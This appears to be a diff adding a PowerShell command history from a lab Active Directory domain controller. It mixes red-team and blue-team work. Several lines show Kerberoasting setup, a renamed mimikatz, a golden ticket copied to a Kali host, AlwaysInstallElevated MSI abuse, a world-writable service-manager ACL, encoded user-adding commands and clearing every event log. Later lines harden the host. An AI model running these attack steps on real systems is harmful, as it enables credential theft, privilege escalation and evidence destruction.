@@ -1,0 +1,199 @@
+Get-ADUser -identity svc_serviceaccount -properties ServicePrincipalNames |Select-Object -ExpandProperty ServicePrincipalNames
+Get-ADObject -Filter 'servicePrincipalName -like "*"' -Properties servicePrincipalName
+Get-ADComputer -Identity AD03 -Properties ServicePrincipalNames
+Get-ADObject -Filter 'ServicePrincipalNames -like "*"' -Properties ServicePrincipalNames | Select-Object -ExpandProperty ServicePrincipalNames
+Get-ADObject -Filter 'ServicePrincipalName -like "*"' -Properties ServicePrincipalName | Select-Object -ExpandProperty ServicePrincipalName
+cd ..
+setpn -s WSSRV/AD03 doug.weldon
+setspn -s WSSRV/AD03 doug.weldon
+Get-ADObject -Filter 'ServicePrincipalName -like "*"' -Properties ServicePrincipalName | Select-Object -ExpandProperty ServicePrincipalName
+setspn /?
+setspn -A obsidianrift.local/KERSRV lily.umney
+Get-ADObject -Filter 'ServicePrincipalName -like "*"' -Properties ServicePrincipalName | Select-Object -ExpandProperty ServicePrincipalName
+import-module activedirectory
+Add-ADGroupMember -Identity "Administrators" -Members lily.umney
+net group administrators /domain
+net localgroup administrators /domain
+Get-ADObject -Filter 'ServicePrincipalName -like "*"' -Properties ServicePrincipalName | Select-Object -ExpandProperty ServicePrincipalName
+New-ADuser -Name "kertest" -SamAccountName kertest -Enabled $true -AccountPassword (ConvertTo-SecureString -AsPlainText "SuperSecure@123!!!" -Force)
+setspn -A obsidianrift.local/kertest kertest
+net user
+Add-ADGroupMember -Identity "Users" -Members kertest
+net user
+ipconfig
+setspn -a OBSIDIANRIFT/MSSQLSVC.OBSIDIANRIFT.LOCAL:9001 OBSIDIANRIFT\MSSQLSVC
+Get-ADObject -Filter 'ServicePrincipalName -like "*"' -Properties ServicePrincipalName | Select-Object -ExpandProperty ServicePrincipalName
+new-object -?
+klist
+Add-Type --AssemblyName System.IdentityModel
+cd windows
+cd .\drivers\
+dir
+mimikatz.exe
+.\mimidrv.sys
+.
+.\mimikatz.exe
+dir
+move mimikatz.exe backup.exe
+.\backup.exe
+dir
+ipconfig
+ssh
+scp
+ls
+cd .\Downloads\mimikatz-master\mimikatz-master\x64\
+ls
+ping 3.0.0.163
+nmap
+netstat -aon | findstr ESTAB  | findstr 3389
+ping 10.0.47.220
+scp .\GoldenTicket.kirbi kali@10.0.47.220:~
+sftp
+sftp kali@10.0.47.220:~
+sftp kali@10.0.47.220
+ftp
+Get-ADGroup -Filter * | Select-Object Name, SID
+Set-Location -Path C:\
+Install-WindowsFeature ADCS-Cert-Authority -IncludeManagementTools
+Install-AdCsCertificationAuthority -CAType "EnterpriseRootCA" -CryptoProviderName "RSA#Microsoft Software Key Storage Provider" -KeyLength 2048 -HashAlgorithmName "SHA256" -ValidityPeriod "Years" -ValidityPeriodUnits "5" -Force
+$params = @{`
+CAType = "EnterpriseRootCA"`
+CryptoProviderName = "RSA#Microsoft Software Key Storage Provider"`
+KeyLength = 2048`
+HashAlgorithmName = "SHA256"`
+ValidityPeriod = "Years"`
+ValidityPeriodUnits = "5"`
+}
+Install-AdcsCertificationAuthority @params -Force
+Install-WindowsFeature -Name ADCS-Cert-Authority -IncludeManagementTools
+Install-AdcsCertificationAuthority -CAType EnterpriseRootCA
+net user blueteam /domain
+Install-AdcsCertificationAuthority -CAType EnterpriseRootCA
+Add-ADGroupMember -Identity 'Backup Operators' -Members aiden.sanchez,anais.goldsmith,angelique.jobson,barry.baker,benny.gosling,bethany.hogg
+cmd
+(Get-ADDomain).DomainSID.Value
+ntdsutil -h
+ntdsutil /?
+Get-ADDomain
+Get-ItemProperty "HKLM:\SYSTEM\CURRENTCONTROLSET\CONTROL\LSA" -name DsrmAdminLogonBehavior
+Get-ItemProperty "HKLM:\SYSTEM\CURRENTCONTROLSET\CONTROL\LSA" 
+New-ItemProperty "HKLM:\SYSTEM\CURRENTCONTROLSET\CONTROL\LSA" -name DsrmAdminLogonBehavior -value 2 -PropertyType DWORD
+reg.exe query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg.exe query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+net use \\tsclient\share
+dir \\tsclient\share
+cp \\tsclient\share\alwe.msi .
+msiexec /quiet /qn /i .\alwe.msi
+net user rottenuser
+ls
+rm .\alwe.msi
+cp \\tsclient\share\exp.msi .
+ls
+msiexec.exe /quiet /qn /i .\alwe.msi
+dir C:\Users\Public
+rm .\exp.msi
+cp \\tsclient\share\exp.msi .
+ls
+msiexec.exe /quiet /qn /i .\exp.msi
+mv .\exp.msi .\Desktop\
+cd .\Desktop\
+msiexec.exe  /qn /i .\exp.msi
+msiexec.exe .\exp.msi
+msiexec.exe /i /passive .\exp.msi
+msiexec.exe /passive /i .\exp.msi
+msiexec.exe
+msiexec.exe /passive /le /i .\exp.msi
+msiexec.exe /passive /le out.log /i .\exp.msi
+cat .\out.log
+msiexec.exe /passive /l* out.log /i .\exp.msi
+cat .\out.log
+ls
+rm .\out.log
+msiexec.exe /passive /i .\exp.msi
+gpupdate /force
+msiexec.exe /passive /i .\exp.msi
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+sc.exe qc msiserver
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v DisableMSI
+msiexec.exe /passive /l*v out.log /i .\exp.msi
+cat .\out.log
+sc.exe restart msiserver
+sc.exe stop msiserver
+sc.exe start msiserver
+sc.exe qc msiserver
+msiexec.exe /passive /l*v out.log /i .\exp.msi
+gpupdate /force
+msiexec.exe /passive /l*v out.log /i .\exp.msi
+cat .\out.log
+gpupdate /force
+gpresult /r | findstr /i "Installer"
+msiexec.exe /passive /l*v out.log /i .\exp.msi
+rm .\out.log
+rm .\exp.msi
+sc.exe sdset scmanager D:(A;;KA;;;WD)
+cmd
+iphlpsvc.exe
+C:\Windows\System32\iphlpsvc.exe
+net user marcus.hutchins
+net user marcus.hutchins /domain
+net user | findstr /i marcus
+net user /domain | findstr /i marcus
+powershell.exe -enc bgBlAHQAIAB1AHMAZQByACAAbQBhAHIAYwB1AHMALgBoAHUAdABjAGgAaQBuAHMAIAAiAHcAYQBuAG4AYQBjAHIAeQAiACAALwBhAGQAZAA=
+powershell.exe -enc bgBlAHQAIAB1AHMAZQByACAAbQBhAHIAYwB1AHMALgBoAHUAdABjAGgAaQBuAHMAIAAiAHcAYQBuAG4AYQBjAHIAeQAiACAALwBhAGQAZAAgAC8AZABvAG0AYQBpAG4A
+New-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon' -Name "AutoAdminLogon" -Value "1" -PropertyType SZ -Force 
+New-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon' -Name "AutoAdminLogon" -Value "1" -PropertyType "String" -Force 
+sc query WdiSxSWinApps
+sc.exe query WdiSxSWinApps
+sc.exe start WdiSxSWinApps
+net user ron.milner
+net localgroup Administrators ron.milner /DEL
+net user ron.milner
+sc.exe start WdiSxSWinApps
+net user ron.milner
+ipconfig
+wevtutil el | ForEach-Object { wevtutil cl "$_" }
+$keep = "blueteam"
+Get-LocalGroupMember -Group "Administrators" | Where-Object{ $_.Name -notlike "*keep" } | ForEach-Object {Remove-LocalGroupMember -Group "Administrators"-Member $_.Name }
+Get-LocalGroup
+Get-ADGroupMember "Administrators"
+(Get-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\TerminalServer\WinStations\RDP-Tcp").PortNumber
+New-NetFirewallRule -DisplayName "Allow RDP" -Direction Inbound -Protocol TCP -LocalPort 3389 -Action Allow
+New-NetFirewallRule -DisplayName "Allow-389" -Direction Inbound -Protocol TCP -LocalPort 380 -Action Allow
+New-NetFirewallRule -DisplayName "Allow-5985" -Direction Inbound -Protocol TCP -LocalPort 5985 -Action Allow
+New-NetFirewallRule -DisplayName "Allow-5986" -Direction Inbound -Protocol TCP -LocalPort 5986 -Action Allow
+Set-NetFirewallProfile -Profile Domain,Public,Private -DefaultInboundAction Block
+netstat -ano | findstr ":8765"
+Get-WindowsFeature AD-Certificate*
+Get-WindowsFeature *enrollment*
+netstat -ano | findstr ":80"
+Disable-NetFirewallRule -DisplayName "Windows Remote Management - Compatibility Mode (HTTP-In)"
+Get-Service spooler
+Stop-Service spooler -Force
+Set-Service spooler -StartupType Disabled
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters" /v LDAPServerIntegrity
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters" /v LDAPServerIntegrity /t REG_DWord /d 2 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters" /v RequireSecuritySignature /t REG_DWORD /d 1 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v LmCompatibilityLevel /t REG_DWORD /d 5 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" /v UseLogonCredential /t REG_DWORD /d 0 / f
+reg query "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest"
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" /v UseLogonCredential /t REG_DWORD /d 0 /f
+reg query "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest"
+shutdown /r /t 0
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v RestrictAnonymous /t REG_DWORD /d 1 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v RestrictAnonymousSAM /t REG_DWORD /d 1 /f
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\parameters" /v NullSessionPipes
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters" /v NullSessionPipes /t REG_MULTI_SZ /d "" /f
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\parameters" /v NullSessionPipes
+Restart-Service lanmanserver -force
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\parameters" /v NullSessionPipes
+netstat -abno
+netstat -ano | findstr LISTENING | findstr /v ":491"
+clear
+Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\SCHANNEL\Protocols\*" -EA SilintlyContinue
+Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\SCHANNEL\Protocols\*" -EA SilentlyContinue
+[Net.ServicePointManager]::SecurityProtocol
+Get-Process -Name python* -ErrorActionSilentlyContinue | Select-Object Id,ProcessName,Path
+Get-Process -Name python* -ErrorAction SilentlyContinue | Select-Object Id,ProcessName,Path
+choco
+Get-ChildItem C:\Users,C:\ProgramData,C:\ -Include *.py -Recurse -ErrorAction SilentlyContinue | Where-Object ( $_.FullName -notmatch "Windows" } | Select-Object FullName -First 200
+Get-ChildItem C:\Users,C:\ProgramData,C:\ -Include *.py -Recurse -ErrorAction SilentlyContinue | Where-Object { $_.FullName -notmatch "Windows" } | Select-Object FullName -First 200
